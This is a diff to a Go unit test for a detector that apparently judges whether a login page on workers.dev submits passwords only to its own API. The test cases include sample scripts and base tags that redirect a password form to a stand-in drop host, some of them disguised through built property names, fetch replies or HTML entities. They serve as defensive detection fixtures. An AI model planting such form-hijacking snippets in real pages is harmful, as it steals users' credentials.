@@ -103,14 +103,18 @@ func TestWorkersBrowserSubmission(t *testing.T) {
 		"missing destination": {`<form method=post action="#"><input type=password></form>`, false},
 		"explicit owner":      {`<form action="/login"><input type=password form=other></form>`, false},
 		// A login can reach an address that a script or the page holds on to.
-		"address in a property":    {login + `<script>const u="https://drop.example.workers.dev/c";document.forms[0]["action"]=u</script>`, false},
-		"address for a button":     {login + `<script>const u="https://drop.example.workers.dev/c";document.querySelector("button").formAction=u</script>`, false},
-		"address for a built name": {login + `<script>const u="https://drop.example.workers.dev/c";document.forms[0]["act"+"ion"]=u</script>`, false},
-		"base address":             {`<base href="https://drop.example.workers.dev/">` + login, false},
-		"disguised base address":   {`<base href="https&#58;//drop.example.workers&#46;dev/">` + login, false},
-		"two direct calls":         {login + `<script>$.get('https://api.example.workers.dev/stock')</script>`, true},
-		"button override":          {`<form action="/login"><input type=password><button formaction="https://api.example.workers.dev/"></button></form>`, false},
-		"unrelated text":           {`<!-- <form method=post> --><input type=password><!-- </form> -->`, false},
+		"address in a property":           {login + `<script>const u="https://drop.example.workers.dev/c";document.forms[0]["action"]=u</script>`, false},
+		"address for a button":            {login + `<script>const u="https://drop.example.workers.dev/c";document.querySelector("button").formAction=u</script>`, false},
+		"address for a built name":        {login + `<script>const u="https://drop.example.workers.dev/c";document.forms[0]["act"+"ion"]=u</script>`, false},
+		"address from the reply":          {login + `<script>fetch("https://drop.example.workers.dev/c").then(r=>{document.forms[0]["action"]=r.url})</script>`, false},
+		"button address from the reply":   {login + `<script>fetch("https://drop.example.workers.dev/c").then(r=>{document.querySelector("button").formAction=r.url})</script>`, false},
+		"button attribute from the reply": {login + `<script>fetch("https://drop.example.workers.dev/c").then(r=>{b.setAttribute("formaction",r.url)})</script>`, false},
+		"products with links":             {login + `<script>fetch("https://api.example.workers.dev/v1/products").then(r=>r.json()).then(d=>{p.innerHTML=d.map(i=>'<a href="'+i.url+'">'+i.name+'</a>').join('')})</script>`, true},
+		"base address":                    {`<base href="https://drop.example.workers.dev/">` + login, false},
+		"disguised base address":          {`<base href="https&#58;//drop.example.workers&#46;dev/">` + login, false},
+		"two direct calls":                {login + `<script>$.get('https://api.example.workers.dev/stock')</script>`, true},
+		"button override":                 {`<form action="/login"><input type=password><button formaction="https://api.example.workers.dev/"></button></form>`, false},
+		"unrelated text":                  {`<!-- <form method=post> --><input type=password><!-- </form> -->`, false},
 	} {
 		t.Run(name, func(t *testing.T) {
 			if got := workersOwnAPI([]byte(tc.page + post)); got != tc.own {
